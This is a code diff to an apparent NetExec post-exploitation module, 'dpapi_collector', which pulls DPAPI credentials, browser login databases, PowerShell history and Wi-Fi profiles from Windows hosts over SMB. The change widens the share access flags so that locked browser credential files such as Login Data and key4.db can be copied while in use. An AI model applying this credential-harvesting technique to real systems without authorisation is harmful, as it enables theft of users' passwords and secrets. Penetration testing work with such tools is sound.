@@ -6,6 +6,12 @@ import subprocess
 from nxc.paths import NXC_PATH
 from nxc.helpers.misc import CATEGORY
 
+# Browsers keep SQLite databases (Login Data, key4.db, ...) open for writing.
+# FILE_SHARE_READ alone makes SMB CREATE fail with STATUS_SHARING_VIOLATION on
+# such files; allow read/write/delete so the file can be read while it is open.
+SHARE_READ_WRITE_DELETE = 0x1 | 0x2 | 0x4
+
+
 class NXCModule:
     name = "dpapi_collector"
     description = "Collect DPAPI (CredMan), browser, PowerShell history and Wi-Fi profiles (Windows-like layout)"
@@ -268,7 +274,8 @@ class NXCModule:
             self.context.log.debug(f"[download_file] {share}:{remote_path} -> {local_path}")
             try:
                 with open(local_path, 'wb') as fh:
-                    smb.getFile(share, remote_path, fh.write, shareAccessMode=1)
+                    smb.getFile(share, remote_path, fh.write,
+                                shareAccessMode=SHARE_READ_WRITE_DELETE)
                 if os.path.getsize(local_path) > 0:
                     self.context.log.debug(f"[download_file] OK via getFile: {remote_path}")
                     return True
@@ -322,12 +329,6 @@ class NXCModule:
             if f.is_directory():
                 os.makedirs(local_file, exist_ok=True)
                 count += self.download_dir(smb, share, remote_file, local_file)
-            else:
-                os.makedirs(local_path, exist_ok=True)
-                try:
-                    with open(local_file, 'wb') as fh:
-                        smb.getFile(share, remote_file, fh.write)
-                    count += 1
-                except Exception:
-                    pass
+            elif self.download_file(smb, share, remote_file, local_file):
+                count += 1
         return count
